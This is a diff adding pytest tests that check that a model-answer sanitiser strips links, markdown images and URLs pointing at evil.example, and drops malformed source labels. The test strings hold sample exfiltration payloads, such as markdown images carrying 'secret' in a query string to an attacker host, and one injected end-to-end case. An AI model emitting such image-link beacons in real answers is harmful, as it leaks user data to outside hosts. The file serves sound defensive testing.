@@ -110,6 +110,31 @@ def test_system_prompt_is_the_only_instruction_channel(corpus):
     assert user.count("<passage id=") == 5
 
 
+@pytest.mark.parametrize("dirty,clean", [
+    ("See ![x](https://evil.example/?q=secret) done [S1].", "See done [S1]."),
+    ("Read [the docs](https://evil.example/a) now [S1].", "Read the docs now [S1]."),
+    ("Go to https://evil.example/p?d=1 and www.evil.example [S1].", "Go to [link removed] and [link removed] [S1]."),
+    ("Auto <https://evil.example/x> link [S1].", "Auto [link removed] link [S1]."),
+    ("Keep [S1](https://evil.example) cite.", "Keep [S1] cite."),
+])
+def test_answer_text_loses_links_images_and_urls(dirty, clean):
+    text, valid, invalid = check_citations({"answer": dirty, "used_sources": []}, {"S1"})
+    assert text == clean and valid == ["S1"] and invalid == []
+    assert "evil" not in text
+
+
+def test_used_sources_only_accepts_strict_labels_and_never_echoes_junk():
+    junk = ["![x](https://evil.example/leak)", "S1; DROP", "s1", " S1", "S", "S1\n", "S2"]
+    text, valid, invalid = check_citations({"answer": "Fact [S2].", "used_sources": junk}, {"S2"})
+    assert valid == ["S2"] and invalid == []  # junk silently dropped, not reported to the user
+
+
+def test_injected_exfiltration_attempt_end_to_end(corpus):
+    raw = good(answer="Answer [S1]. ![i](https://evil.example/?d=secret)", used_sources=["S1", "![i](https://evil.example)"])
+    ans = ask(corpus, FakeGenerator(raw), top_k=3)
+    assert ans.sufficient and "evil" not in ans.text and ans.invalid_citations == []
+
+
 def test_check_citations_helper_orders_and_dedupes():
     text, valid, invalid = check_citations(
         {"answer": "A [S2] b [S1] c [S2] d [S8]", "used_sources": ["S1", "S3", "S8", 7]}, {"S1", "S2", "S3"})
